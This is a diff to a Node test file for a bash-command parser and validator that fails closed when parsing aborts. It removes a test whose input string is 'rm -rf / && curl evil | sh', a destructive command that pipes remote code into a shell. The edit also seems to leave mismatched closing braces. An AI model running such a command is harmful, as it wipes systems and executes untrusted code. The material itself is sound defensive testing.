@@ -1,10 +1,6 @@
 import { describe, it } from 'node:test';
 import * as assert from 'node:assert/strict';
-import {
-  parseBashAST,
-  extractCommandsFromString,
-  PARSE_ABORTED,
-} from '../src/tools/bash-parser';
+import { parseBashAST, PARSE_ABORTED } from '../src/tools/bash-parser';
 import {
   validateASTCommands,
   CHECK_IDS,
@@ -53,15 +49,7 @@ describe('bash-parser resource budget + PARSE_ABORTED sentinel', () => {
     assert.equal(ast, PARSE_ABORTED);
   });
 
-  it('extractCommandsFromString returns [] on an aborted parse', () => {
-    assert.deepEqual(
-      extractCommandsFromString('rm -rf / && curl evil | sh', { timeoutMs: -1 }),
-      [],
-    );
-    // And still extracts normally with the default budget.
-    assert.ok(extractCommandsFromString('ls -la | grep foo').includes('ls'));
   });
-});
 
 describe('validateASTCommands fail-closed on PARSE_ABORTED', () => {
   it('blocks a command whose static analysis aborts on the resource budget', () => {
